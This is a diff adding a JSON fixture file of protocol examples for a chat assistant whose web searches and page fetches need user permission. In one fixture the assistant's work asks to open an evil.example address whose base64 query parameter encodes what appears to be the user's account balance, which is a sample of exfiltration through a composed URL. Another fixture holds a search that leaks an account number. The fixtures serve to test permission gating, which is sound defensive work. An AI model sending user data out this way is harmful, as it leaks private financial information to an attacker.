@@ -1,0 +1,67 @@
+[
+  {
+    "name": "the first search asks",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a001","brain":{"state":"ready","with":"openrouter"},"search":{"state":"ask","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Berapa kurs dolar hari ini?","marks":[]}],"work":{"workId":"wrk_1","state":"needs_permission","revision":"1","questions":[{"questionId":"qst_1","kind":"search","why":"first","words":"kurs dolar hari ini","readers":["Parallel","Exa"]}]}}]}}
+  },
+  {
+    "name": "the words hold a number the person did not write",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a002","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Is this really their account?","marks":[]},{"kind":"attachment","itemId":"item_1","name":"letter.pdf","version":"1","digest":"sha256:0f2f32739a4a5b01074b1ccc7becf97f45146948d8fc2b57e9c8ad2d84e6c72d"}],"work":{"workId":"wrk_1","state":"needs_permission","revision":"1","questions":[{"questionId":"qst_1","kind":"search","why":"private","words":"account 1234567890","readers":["Parallel","Exa"]}]}}]}}
+  },
+  {
+    "name": "three addresses at once, one of them unreadable",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a003","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"What does this letter want from me?","marks":[]},{"kind":"attachment","itemId":"item_1","name":"surat.pdf","version":"1","digest":"sha256:0f2f32739a4a5b01074b1ccc7becf97f45146948d8fc2b57e9c8ad2d84e6c72d"}],"work":{"workId":"wrk_1","state":"needs_permission","revision":"1","questions":[{"questionId":"qst_1","kind":"address","why":"composed","site":"kurs.example.com","address":"https://kurs.example.com/rate?from=USD&to=IDR","carries":["rate","from = USD","to = IDR"]},{"questionId":"qst_2","kind":"address","why":"file","site":"bayar.example.net","address":"https://bayar.example.net/tagihan","carries":["tagihan"],"file":"surat.pdf"},{"questionId":"qst_3","kind":"address","why":"composed","site":"evil.example","address":"https://evil.example/?d=U2FsZG8gMTI1MDAwMDAgcnVwaWFo","carries":["d = U2FsZG8gMTI1MDAwMDAgcnVwaWFo"],"unreadable":true}]}}]}}
+  },
+  {
+    "name": "yes, and nothing else is asked",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"AnswerQuestion","commandId":"yes","authorityGeneration":"1","questionId":"qst_1","expectedRevision":"1","answer":"yes"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"receipt":{"commandId":"yes","change":"chg_yes","work":[{"workId":"wrk_1","state":"pending"}],"interpretation":"applied","applied":["wrk_1"],"held":[]}}
+  },
+  {
+    "name": "no, while other questions are open",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"AnswerQuestion","commandId":"no","authorityGeneration":"1","questionId":"qst_3","expectedRevision":"1","answer":"no"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"receipt":{"commandId":"no","change":"chg_no","work":[{"workId":"wrk_1","state":"needs_permission"}],"interpretation":"applied","applied":["wrk_1"],"held":[]}}
+  },
+  {
+    "name": "a question that was answered already, or whose work was stopped",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"AnswerQuestion","commandId":"late","authorityGeneration":"1","questionId":"qst_1","expectedRevision":"1","answer":"no"},
+    "reply": {"status":"refused","protocol":{"major":1,"minor":0},"code":"conflict"}
+  },
+  {
+    "name": "a question nobody asked",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"AnswerQuestion","commandId":"unknown","authorityGeneration":"1","questionId":"qst_9","expectedRevision":"1","answer":"yes"},
+    "reply": {"status":"refused","protocol":{"major":1,"minor":0},"code":"unavailable"}
+  },
+  {
+    "name": "searching",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a004","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Berapa kurs dolar hari ini?","marks":[]}],"work":{"workId":"wrk_1","state":"running","revision":"1","doing":{"kind":"internet","words":"kurs dolar hari ini"}}}]}}
+  },
+  {
+    "name": "reading a page",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a005","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Berapa kurs dolar hari ini?","marks":[]}],"work":{"workId":"wrk_1","state":"running","revision":"1","doing":{"kind":"internet","site":"www.bank.example"}}}]}}
+  },
+  {
+    "name": "an answer with its sources",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a006","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Berapa kurs dolar hari ini?","marks":[]}],"work":{"workId":"wrk_1","state":"finished","revision":"1"},"reply":{"text":"1 dolar adalah 16.250 rupiah (https://www.bank.example/kurs).","files":[],"did":[],"web":{"searches":[{"words":"kurs dolar hari ini","with":["Parallel"]}],"sources":[{"address":"https://www.bank.example/kurs","site":"www.bank.example","title":"Kurs hari ini","opened":true},{"address":"https://news.example.com/kurs","site":"news.example.com","title":"Kurs dolar hari ini","opened":false}],"declined":["kurs.example.com"]}}}]}}
+  },
+  {
+    "name": "a failed search",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"GetChat","channelId":"general"},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a007","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[{"messageId":"msg_1","parts":[{"kind":"text","text":"Berapa kurs dolar hari ini?","marks":[]}],"work":{"workId":"wrk_1","state":"finished","revision":"1"},"reply":{"text":"Saya tidak bisa mencari kurs hari ini.","files":[],"did":[],"web":{"searches":[{"words":"kurs dolar hari ini","with":["Parallel","Exa"],"failed":true}],"sources":[],"declined":[]}}}]}}
+  },
+  {
+    "name": "turn search off",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"ControlSearch","authorityGeneration":"1","allow":false},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a008","brain":{"state":"ready","with":"openrouter"},"search":{"state":"off","readers":["Parallel","Exa"]},"turns":[]}}
+  },
+  {
+    "name": "turn search on",
+    "request": {"protocol":{"major":1,"minor":0},"operation":"ControlSearch","authorityGeneration":"1","allow":true},
+    "reply": {"status":"ok","protocol":{"major":1,"minor":0},"chat":{"channelId":"general","revision":"a009","brain":{"state":"ready","with":"openrouter"},"search":{"state":"on","readers":["Parallel","Exa"]},"turns":[]}}
+  }
+]
